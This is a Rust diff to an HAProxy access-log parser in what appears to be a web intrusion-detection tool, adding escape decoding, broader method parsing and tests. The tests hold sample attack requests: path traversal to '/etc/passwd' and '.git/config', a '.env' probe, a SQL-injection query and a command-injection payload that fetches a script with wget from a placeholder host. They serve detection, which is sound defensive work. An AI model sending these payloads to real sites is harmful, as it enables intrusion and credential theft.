@@ -5,6 +5,10 @@ use crate::signatures::{
     MAX_HOST_LENGTH, MAX_USER_AGENT_LENGTH,
 };
 use serde::Serialize;
+use std::borrow::Cow;
+
+/// How much of a method is kept: a client can send any length.
+pub const MAX_METHOD_LENGTH: usize = 32;
 
 /// One parsed HAProxy access-log line, matching Python `guardd.parser.ParsedRequest`.
 #[derive(Debug, Clone, PartialEq, Eq, Serialize)]
@@ -62,8 +66,20 @@ impl ParsedRequest {
     }
 }
 
-/// Parse one HAProxy access-log line without regular expressions.
-pub fn parse_access_line(line: &str, sigs: &SignatureEngine) -> Option<ParsedRequest> {
+/// The fields every HTTP access line starts with; `remainder` is the rest,
+/// from the termination state on.
+struct AccessHead<'a> {
+    client_ip: &'a str,
+    stamp: &'a str,
+    frontend: &'a str,
+    backend: &'a str,
+    times: &'a str,
+    status: u16,
+    bytes_out: u64,
+    remainder: &'a str,
+}
+
+fn access_head(line: &str) -> Option<AccessHead<'_>> {
     let trimmed = line.trim();
     if trimmed.is_empty() {
         return None;
@@ -77,7 +93,7 @@ pub fn parse_access_line(line: &str, sigs: &SignatureEngine) -> Option<ParsedReq
     // 2. "[<stamp>]"
     let rest = rest.strip_prefix('[')?;
     let close_bracket = memchr::memchr(b']', rest.as_bytes())?;
-    let stamp_str = &rest[..close_bracket];
+    let stamp = &rest[..close_bracket];
     let rest = skip_ws_required(&rest[close_bracket + 1..])?;
 
     // 3. frontend, backend, times, status, bytes
@@ -93,8 +109,73 @@ pub fn parse_access_line(line: &str, sigs: &SignatureEngine) -> Option<ParsedReq
     let (bytes_tok, rest) = next_token(rest)?;
     let bytes_out = parse_bytes(bytes_tok)?;
     let remainder = skip_ws_required(rest)?;
+    Some(AccessHead {
+        client_ip,
+        stamp,
+        frontend,
+        backend,
+        times,
+        status,
+        bytes_out,
+        remainder,
+    })
+}
 
-    let ts = parse_stamp(stamp_str);
+/// True for an HTTP access line `parse_access_line` found no request in:
+/// a request nothing looked at. A TCP or plain HAProxy line is not one.
+pub fn is_unread_access_line(line: &str) -> bool {
+    access_head(line).is_some_and(|h| h.times.split('/').count() == 5)
+}
+
+/// HAProxy writes a double quote, a control character and any byte that is
+/// not ASCII in a request target as `#XX`: turned into the `%XX` they mean,
+/// so nobody after this reads them as the start of a fragment. `#23`
+/// becomes the `#` it stands for: a fragment here, as in the path shield.
+/// An escape cut off at the log line limit stays as it is.
+fn unescape_logged_uri(uri: &str) -> Cow<'_, str> {
+    if memchr::memchr(b'#', uri.as_bytes()).is_none() {
+        return Cow::Borrowed(uri);
+    }
+    let mut out = String::with_capacity(uri.len());
+    let mut rest = uri;
+    while let Some(pos) = rest.find('#') {
+        out.push_str(&rest[..pos]);
+        rest = &rest[pos + 1..];
+        let code = rest.as_bytes().get(..2);
+        if code == Some(b"23") {
+            out.push('#');
+            rest = &rest[2..];
+        } else if code.is_some_and(|c| c.iter().all(u8::is_ascii_hexdigit)) {
+            out.push('%');
+        } else {
+            out.push('#');
+        }
+    }
+    out.push_str(rest);
+    Cow::Owned(out)
+}
+
+/// A method is any HTTP token: HAProxy passes them all on to the site.
+pub fn is_http_token(text: &str) -> bool {
+    !text.is_empty()
+        && text
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b"!#$%&'*+-.^_`|~".contains(&b))
+}
+
+/// Parse one HAProxy access-log line without regular expressions.
+pub fn parse_access_line(line: &str, sigs: &SignatureEngine) -> Option<ParsedRequest> {
+    let AccessHead {
+        client_ip,
+        stamp,
+        frontend,
+        backend,
+        times,
+        status,
+        bytes_out,
+        remainder,
+    } = access_head(line)?;
+    let ts = parse_stamp(stamp);
     let term = next_token(remainder).map(|(t, _)| t).unwrap_or("");
 
     // 4. Tail: "<METHOD> <URI> HTTP/<ver>", a request line HAProxy cut at
@@ -132,6 +213,8 @@ pub fn parse_access_line(line: &str, sigs: &SignatureEngine) -> Option<ParsedReq
         }
         return None;
     };
+    let uri = unescape_logged_uri(uri);
+    let uri = uri.as_ref();
 
     // Only parse labelled metadata before the request line: the URI is client-controlled.
     let prefix = &remainder[..tail_start];
@@ -165,7 +248,7 @@ pub fn parse_access_line(line: &str, sigs: &SignatureEngine) -> Option<ParsedReq
         status,
         frontend: frontend.to_string(),
         backend: backend.to_string(),
-        method: method.to_string(),
+        method: truncate_chars(method, MAX_METHOD_LENGTH).to_string(),
         path,
         host,
         bad_request: false,
@@ -504,7 +587,7 @@ fn find_ban_reason(prefix: &str) -> &str {
     ""
 }
 
-/// Match `(?P<method>[A-Z]{3,10})\s+(?P<uri>\S+)\s+(?P<proto>HTTP/[0-9.]+)\s*$` from the right.
+/// Match `(?P<method>TOKEN)\s+(?P<uri>\S+)\s+(?P<proto>HTTP/[0-9.]+)\s*$` from the right.
 fn parse_access_tail(remainder: &str) -> Option<(usize, &str, &str, &str)> {
     let trimmed = remainder.trim_end();
     if trimmed.is_empty() {
@@ -533,14 +616,14 @@ fn parse_access_tail(remainder: &str) -> Option<(usize, &str, &str, &str)> {
         return None;
     }
 
-    // 3. method token before uri: 3..=10 uppercase ASCII letters
+    // 3. method token before uri
     let before_uri = before_proto[..uri_start].trim_end();
     if before_uri.is_empty() {
         return None;
     }
     let method_start = rfind_ws(before_uri.as_bytes()).map(|i| i + 1).unwrap_or(0);
     let method = &before_uri[method_start..];
-    if !(3..=10).contains(&method.len()) || !method.bytes().all(|b| b.is_ascii_uppercase()) {
+    if !is_http_token(method) {
         return None;
     }
     Some((method_start, method, uri, proto))
@@ -560,7 +643,7 @@ fn parse_cut_tail(remainder: &str) -> Option<(usize, &str, &str, &str)> {
     let rest = &remainder[method_start..];
     let method_end = rest.find(' ')?;
     let method = &rest[..method_end];
-    if !(3..=10).contains(&method.len()) || !method.bytes().all(|b| b.is_ascii_uppercase()) {
+    if !is_http_token(method) {
         return None;
     }
     let uri = rest[method_end + 1..].trim_end();
@@ -714,9 +797,68 @@ mod tests {
         );
         let bad = format!("{head}<BADREQ>");
         assert!(parse_access_line(&bad, &sigs).unwrap().bad_request);
-        // No method after the fields: not a request line.
-        let junk = format!("{head}lowercase /x");
+        // No method after the fields: not a request line, and counted.
+        let junk = format!("{head}/only/a/path");
         assert!(parse_access_line(&junk, &sigs).is_none());
+        assert!(is_unread_access_line(&junk));
+        let tcp = "2026-04-12T10:00:00+00:00 gw haproxy[1]: 203.0.113.9:12345 \
+                   [12/Apr/2026:10:00:00.000] ft_tcp bk_tcp/s1 1/0/212 212 -- 1/1/0/0/0 0/0";
+        assert!(!is_unread_access_line(tcp), "a TCP line holds no request");
+    }
+
+    fn logged(request: &str) -> String {
+        format!(
+            "2026-04-12T10:00:00+00:00 gw haproxy[1]: 203.0.113.9:12345 \
+             [12/Apr/2026:10:00:00.000] fe_https~ be_app/s1 0/0/1/2/3 200 123 ---- \
+             1/1/0/0/0 0/0 id=abc host=app.example ua=curl/8.0 auth_user=- {request}"
+        )
+    }
+
+    // HAProxy logs a quote as #22; the site gets it as sent.
+    #[test]
+    fn a_quote_in_the_url_does_not_hide_the_rest() {
+        let sigs = SignatureEngine::builtin();
+        let read = |request: &str| parse_access_line(&logged(request), &sigs).expect("read");
+
+        let req = read("GET /#22/../.git/config HTTP/1.1");
+        assert_eq!(req.path, "/.git/config");
+        assert_eq!(sigs.classify_path(&req.path), "vcs");
+        let req = read("GET /a#22/../../etc/passwd HTTP/1.1");
+        assert_eq!(req.path_flag, "path-traversal");
+        // The absolute form HTTP/2 is logged in.
+        let req = read("GET http://h2.example/#22/../.git/config HTTP/2.0");
+        assert_eq!(req.path, "/.git/config");
+        assert_eq!(req.host, "app.example");
+        // In the query: what follows the quote is looked at as well.
+        let req = read("GET /x?a=#22&id=1+union+select+password+from+users HTTP/1.1");
+        assert_eq!(req.observation_flags, ["observe:sql-injection"]);
+        let req = read("GET /x?a=#22&cmd=;wget+http://192.0.2.1/a.sh HTTP/1.1");
+        assert_eq!(req.query_flag, "fetch-and-run");
+        // Bytes that are not ASCII are escaped the same way.
+        assert_eq!(read("GET /caf#C3#A9 HTTP/1.1").path, "/caf\u{e9}");
+        // An escaped '#' is a fragment, as the path shield reads it.
+        assert_eq!(read("GET /.env#23x HTTP/1.1").path, "/.env");
+        // Cut in the middle of an escape: what is there is kept.
+        assert_eq!(read("GET /long/#22/name#2").path, "/long/\"/name");
+        assert_eq!(read("GET /long/name#").path, "/long/name");
+    }
+
+    // HAProxy forwards any token as a method, so any token is a request.
+    #[test]
+    fn any_method_is_read() {
+        let sigs = SignatureEngine::builtin();
+        for method in ["get", "GO", "M-SEARCH", "GETGETGETGET", "RDG_OUT_DATA"] {
+            for end in [" HTTP/1.1", ""] {
+                let line = logged(&format!("{method} /.git/config{end}"));
+                let req = parse_access_line(&line, &sigs).expect(method);
+                assert_eq!(req.method, method);
+                assert_eq!(req.path, "/.git/config");
+                assert_eq!(req.protocol, end.trim());
+            }
+        }
+        let long = "A".repeat(500);
+        let req = parse_access_line(&logged(&format!("{long} /x HTTP/1.1")), &sigs).expect("read");
+        assert_eq!(req.method.len(), MAX_METHOD_LENGTH);
     }
 
     // Only the frontend's own refusals name a host it does not serve: its
